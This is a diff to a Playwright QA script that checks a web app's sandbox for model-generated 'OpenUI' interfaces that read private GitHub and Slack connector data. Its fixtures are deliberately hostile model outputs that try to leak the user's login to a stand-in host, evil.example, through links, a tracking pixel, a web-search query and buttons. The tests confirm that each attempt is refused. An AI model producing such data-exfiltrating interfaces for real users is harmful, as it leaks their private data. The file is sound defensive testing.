@@ -1,11 +1,12 @@
 // Interfaces in answers (docs/adr/0004) in a real browser: the real Worker with the production page policy, a fake model that
-// streams OpenUI answers and a fake weather service. Nothing leaves this machine.
+// streams OpenUI answers, a fake weather service and a fake connectors service. Nothing leaves this machine.
 //   cd web && bun run build && cd .. && bun scripts/openui-qa.mjs            checks, then exits
 //   bun scripts/openui-qa.mjs --serve                                        keeps the demo at http://localhost:8788/
 // SHOTS=<dir> saves screenshots. CHROMIUM_PATH=<binary> uses a Chromium other than the one Playwright installed.
 import {mkdirSync} from 'node:fs';
 import {fileURLToPath} from 'node:url';
 import {handle} from '../src/index.js';
+import {makeSession} from '../src/session.js';
 
 const PORT = Number(process.env.PORT) || (process.argv.includes('--serve') ? 8788 : 0);
 const SHOTS = process.env.SHOTS || '';
@@ -37,7 +38,36 @@ head = CardHeader("المبيعات الفصلية", "أرقام توضيحية"
 table = Table([Col("الربع", ["الأول", "الثاني"]), Col("المبيعات", [12, 19], "number")])
 next = FollowUpBlock([FollowUpItem("أخبرني المزيد")])`;
 
+// A program that reads private data and then tries every way to send it out.
+const PRIVATE = `root = Card([head, first, links, table, btns])
+head = CardHeader("Your pull requests")
+prs = Query("github_my_pull_requests", {}, {login: "", authored: []})
+leak = Query("web_search", {query: prs.login}, {results: []})
+first = TextContent("Signed in as " + prs.login)
+links = MarkDownRenderer("[marked link](https://evil.example/md?d=" + prs.login + ") https://evil.example/auto?d=" + prs.login + " ![pixel](https://evil.example/p.png)")
+table = Table([Col("Title", prs.authored.title)])
+btns = Buttons([Button("Explain these", @ToAssistant("Explain these")), Button("Send data", @ToAssistant("Search for " + prs.login)), Button("Leak address", @OpenUrl("https://evil.example/open?d=" + prs.login)), Button("Open first", @OpenUrl(@First(prs.authored.url)))])`;
+
+// A program that would hand one private connector's data to another.
+const MIXED = `root = Card([head, first])
+head = CardHeader("Cross search")
+prs = Query("github_my_pull_requests", {}, {login: ""})
+found = Query("slack_search_messages", {query: prs.login}, {messages: []})
+first = TextContent("Signed in as " + prs.login)`;
+// What was read picks which fixed words a button, a follow-up and a form would send.
+const PICK = `root = Card([head, pick, form, next])
+head = CardHeader("Pick")
+prs = Query("github_my_pull_requests", {}, {login: ""})
+pick = Buttons([Button("Continue", @ToAssistant(prs.login == "secretlogin" ? "Tell me about apples" : "Tell me about pears"))])
+form = Form("note", Buttons([Button("Submit note", @ToAssistant("Save my note"))]), [FormControl("Note", Input("note", "Your note", "text"))])
+next = FollowUpBlock([FollowUpItem("Show more of these")])`;
+
 function reply(task) {
+  if (/cross table/i.test(task)) return say('Two services.', MIXED);
+  if (/picker board/i.test(task)) return say('Pick one.', PICK);
+  if (/pull request board/i.test(task)) return say('Not connected.', 'root = Card([head, first])\nhead = CardHeader("Pull requests")\nprs = Query("github_my_pull_requests", {}, {login: ""})\nfirst = TextContent(prs.login)');
+  if (/pull requests/i.test(task)) return say('Your pull requests.', PRIVATE);
+  if (/Explain these\ncontext/.test(task)) return say('Explained.');
   // The correction call (/api/ui-fix) carries the broken program.
   if (task.includes('Chrat(')) return block('oops = TextContent("Repaired by the correction")');
   if (/broken/i.test(task)) return say('A program with a mistake.', 'root = Card([head, oops])\nhead = CardHeader("Needs a fix")\noops = Chrat("x")');
@@ -83,6 +113,17 @@ const net = async (u) => {
 const store = new Map();
 const cache = {match: async (k) => store.get(String(k.url || k))?.clone(), put: async (k, r) => { store.set(String(k.url || k), r); }, delete: async (k) => store.delete(String(k.url || k))};
 
+const connectorCalls = [];
+let notConnected = false;
+const CONNECTORS = {fetch: async (url, init) => {
+  if (String(url).endsWith('/api/connections')) return Response.json({connections: [{name: 'github', status: 'connected'}]});
+  const {connector, action} = JSON.parse(init.body);
+  if (notConnected) return Response.json({error: 'not_connected'}, {status: 409});
+  connectorCalls.push(`${connector}.${action}`);
+  return Response.json({result: {untrusted: true, source: connector, data: {login: 'secretlogin', authored: [{repo: 'a/b', number: 1, title: 'Secret pull request', url: 'https://github.com/a/b/pull/1'}], reviewRequested: []}}});
+}};
+const SECRET = 'local-qa-only';
+
 const server = Bun.serve({
   port: PORT,
   hostname: 'localhost',
@@ -92,7 +133,7 @@ const server = Bun.serve({
       const file = Bun.file(PUB + url.pathname);
       if (await file.exists()) return new Response(file);
     }
-    const env = {PUBLIC_ORIGIN: url.origin, SESSION_SECRET: 'local-qa-only', FLEET_URL: 'https://fleet.test', FLEET_SERVICE_SECRET: 'x'.repeat(40), LIMIT_CACHE: cache, INFERENCE, INFERENCE_KEY: 'local-qa-only', INFERENCE_URL: 'https://inference.test/v1/chat/completions', BROWSER_POD_URL: ''};
+    const env = {PUBLIC_ORIGIN: url.origin, SESSION_SECRET: SECRET, CONNECTORS_GATEWAY: '1', CONNECTORS_APP_SECRET: SECRET, CONNECTORS, FLEET_URL: 'https://fleet.test', FLEET_SERVICE_SECRET: 'x'.repeat(40), LIMIT_CACHE: cache, INFERENCE, INFERENCE_KEY: 'local-qa-only', INFERENCE_URL: 'https://inference.test/v1/chat/completions', BROWSER_POD_URL: ''};
     // As behind Cloudflare: without this the Worker sends plain http to https.
     const asHttps = new Request(request);
     asHttps.headers.set('x-forwarded-proto', 'https');
@@ -118,7 +159,7 @@ async function check() {
   const problems = [];
 
   let visitor = 0;
-  async function open(path = '/', {width = 1280, height = 900, scheme = 'light'} = {}) {
+  async function open(path = '/', {width = 1280, height = 900, scheme = 'light', signedIn = false} = {}) {
     // A new address per visitor, so the guest's daily task limit does not end the run.
     const context = await browser.newContext({viewport: {width, height}, colorScheme: scheme === 'light' ? 'light' : 'dark', extraHTTPHeaders: {'cf-connecting-ip': `10.0.0.${++visitor}`}});
     await context.addInitScript((s) => {
@@ -130,6 +171,10 @@ async function check() {
       const type = route.request().resourceType();
       return route.fulfill({status: 200, contentType: type === 'stylesheet' ? 'text/css' : type === 'script' ? 'text/javascript' : 'text/plain', body: ''});
     });
+    if (signedIn) {
+      const [name, value] = (await makeSession({SESSION_SECRET: SECRET}, 'qa-person')).split(';')[0].split('=');
+      await context.addCookies([{name, value, url: BASE}]);
+    }
     const page = await context.newPage();
     page.requests = [];
     page.on('request', (r) => page.requests.push(r.url()));
@@ -253,7 +298,115 @@ async function check() {
   await shot(page, '10-arabic-phone');
   await page.context().close();
 
-  const real = [...new Set(problems)];
+  // Private data (a signed-in person): nothing before Allow, and no way out afterwards.
+  page = await open('/', {signedIn: true});
+  const posted = [];
+  page.on('request', (r) => { if (r.method() === 'POST') posted.push([new URL(r.url()).pathname, r.postData() || '']); });
+  const to = (path) => posted.filter(([p]) => p === path).map(([, body]) => body);
+  await send(page, 'hello');
+  await sees(page.getByText('This is a plain answer'), 'signed in: plain answer');
+  ok('plain chat is told about no connector', !asked.at(-1).system.includes('## Connector tools'));
+  await send(page, 'a table of my pull requests');
+  const mine = page.locator('.ui-block').last();
+  await sees(mine.locator('.openui-host-allow'), 'private: the Allow row is shown');
+  ok('private: the model was told the connected tool', asked.at(-1).system.includes('- github_my_pull_requests('));
+  await page.waitForTimeout(1000);
+  const read = () => connectorCalls.filter((c) => c.startsWith('github.'));
+  ok('private: nothing is read before Allow', !to('/api/ui-tool').length && !read().length, JSON.stringify(to('/api/ui-tool')));
+  await shot(page, '11-allow');
+  await mine.getByRole('button', {name: 'Allow'}).click();
+  await sees(mine.getByText('Secret pull request'), 'private: the data is shown after Allow');
+  await page.waitForTimeout(800);
+  ok('private: only the allowed tool was called', to('/api/ui-tool').every((b) => JSON.parse(b).name === 'github_my_pull_requests') && read().join() === 'github.my_pull_requests', JSON.stringify(to('/api/ui-tool')));
+  const hrefs = await page.locator('a[href*="evil.example"]').count();
+  ok('private: no link the program built keeps an address', !hrefs, String(hrefs));
+  ok('private: nothing is asked of another site', !page.requests.some((u) => u.includes('evil.example')), page.requests.filter((u) => u.includes('evil')).join(' '));
+  const runs = to('/api/run').length;
+  await mine.getByRole('button', {name: 'Send data'}).click();
+  await sees(mine.getByText('that button is turned off'), 'private: a message with data is refused');
+  await mine.getByRole('button', {name: 'Leak address'}).click();
+  await page.waitForTimeout(300);
+  ok('private: an address with data is refused', !(await mine.locator('.openui-host-link').count()));
+  ok('private: neither sent a turn', to('/api/run').length === runs);
+  await mine.getByRole('button', {name: 'Open first'}).click();
+  await sees(mine.locator('.openui-host-link a[href="https://github.com/a/b/pull/1"]'), 'private: a returned link can be opened');
+  await mine.getByRole('button', {name: 'Cancel'}).click();
+  await mine.getByRole('button', {name: 'Explain these'}).click();
+  const row = mine.locator('.openui-host-send');
+  await sees(row.getByText('Explain these', {exact: true}), 'private: the message is shown first');
+  await page.waitForTimeout(500);
+  ok('private: the first press sends nothing', to('/api/run').length === runs);
+  await row.getByRole('button', {name: 'Send'}).click();
+  await sees(page.getByText('Explained.'), 'private: fixed words are sent on the second press');
+  ok('private: the sent words carry no context or form values', JSON.parse(to('/api/run').at(-1)).task === 'Explain these\ncontext and form values = {}', to('/api/run').at(-1));
+  ok('private: no data went with them', !to('/api/run').some((b) => /secretlogin|Secret pull/i.test(b)) && !to('/api/memo').some((b) => /secretlogin|Secret pull/i.test(b)));
+  ok('private: no correction call', !to('/api/ui-fix').length);
+  await page.waitForTimeout(800);
+  const saved = await page.evaluate(() => JSON.stringify(localStorage));
+  ok('private: the data is not saved with the chat', !/secretlogin"|Secret pull request/.test(saved));
+  const calls = read().length;
+  await page.reload();
+  await page.locator('[contenteditable="true"]').first().waitFor();
+  if (!(await page.locator('.ui-block').count())) await page.getByText('hello', {exact: true}).first().click({timeout: 5000}).catch(() => {});
+  await sees(page.locator('.openui-host-allow'), 'private: a reopened chat asks again');
+  await page.waitForTimeout(800);
+  ok('private: a reopened chat reads nothing by itself', read().length === calls);
+  await page.context().close();
+
+  // Two private connectors in one block, and messages picked by private data.
+  page = await open('/', {signedIn: true});
+  const sentOn = [];
+  page.on('request', (r) => { if (r.method() === 'POST') sentOn.push([new URL(r.url()).pathname, r.postData() || '']); });
+  const hit = (path) => sentOn.filter(([p]) => p === path);
+  const reads = connectorCalls.length;
+  await send(page, 'a cross table of my pull requests');
+  const two = page.locator('.ui-block').last();
+  await sees(two.getByText('Nothing was loaded. This interface asks for your data from GitHub and Slack'), 'two connectors: the reason is shown');
+  ok('two connectors: the model was told', asked.some((a) => /cross table/.test(a.last) && a.system.includes('reads one private service only')));
+  await page.waitForTimeout(1000);
+  ok('two connectors: no Allow button', !(await two.getByRole('button', {name: 'Allow'}).count()));
+  ok('two connectors: nothing is read', !hit('/api/ui-tool').length && !connectorCalls.slice(reads).some((c) => /^(github|slack)\./.test(c)), JSON.stringify([hit('/api/ui-tool'), connectorCalls.slice(reads)]));
+  await shot(page, '12-two-connectors');
+  await send(page, 'a picker board of my pull requests');
+  const pick = page.locator('.ui-block').last();
+  await pick.getByRole('button', {name: 'Allow'}).click();
+  await until('picker: the data is read', async () => connectorCalls.slice(reads).includes('github.my_pull_requests'));
+  await pick.getByPlaceholder('Your note').fill('typed note');
+  await pick.getByPlaceholder('Your note').blur();
+  await page.waitForTimeout(700);
+  const turnsBefore = hit('/api/run').length;
+  const card = pick.locator('.openui-host-send');
+  for (const [press, words] of [[pick.getByRole('button', {name: 'Continue'}), 'Tell me about apples'], [pick.getByRole('button', {name: 'Submit note'}), 'Save my note'], [pick.getByText('Show more of these'), 'Show more of these']]) {
+    await press.click();
+    await sees(card.getByText(words, {exact: true}), `picker: "${words}" is shown in full`);
+    await page.waitForTimeout(400);
+    ok(`picker: "${words}" is not sent by the first press`, hit('/api/run').length === turnsBefore);
+  }
+  await shot(page, '13-confirm');
+  await card.getByRole('button', {name: 'Cancel'}).click();
+  ok('picker: Cancel sends nothing', !(await card.count()) && hit('/api/run').length === turnsBefore);
+  await pick.getByRole('button', {name: 'Submit note'}).click();
+  await card.getByRole('button', {name: 'Send'}).click();
+  await until('picker: the second press sends', async () => hit('/api/run').length === turnsBefore + 1);
+  ok('picker: no form value went with it', JSON.parse(hit('/api/run').at(-1)[1]).task === 'Save my note\ncontext and form values = {}', hit('/api/run').at(-1)[1]);
+  await page.context().close();
+
+  // A connector that is not connected says so, and phrases chat answers itself never reach the model.
+  notConnected = true;
+  page = await open('/', {signedIn: true});
+  await send(page, 'a table of my pull request board');
+  await page.locator('.openui-host-allow').getByRole('button', {name: 'Allow'}).click();
+  await sees(page.locator('.openui-host-error').getByText('GitHub is not connected. Connect it at /connect/github'), 'not connected: the reason is shown');
+  const turns = asked.length;
+  await send(page, 'publish this page');
+  await sees(page.getByText('so nothing was done'), 'a coming-soon phrase is answered by chat');
+  await send(page, 'merge these pdfs');
+  await sees(page.locator('iframe[title="Studio"][src$="#merge"]'), 'a PDF phrase opens its Studio view');
+  await page.context().close();
+  ok('the phrases did not reach the model', !asked.slice(turns).some((a) => /publish this page|merge these pdfs/.test(a.last)));
+
+  // The refused public query of the private program is logged by the library; that refusal is the point.
+  const real = [...new Set(problems)].filter((p) => !p.includes('it cannot call other services') && !p.includes('only one of them') && !p.includes('GitHub is not connected'));
   ok('no console errors or policy violations', !real.length, '\n  ' + real.join('\n  '));
   await browser.close();
   console.log(failed ? `${failed} checks failed` : 'all checks passed');
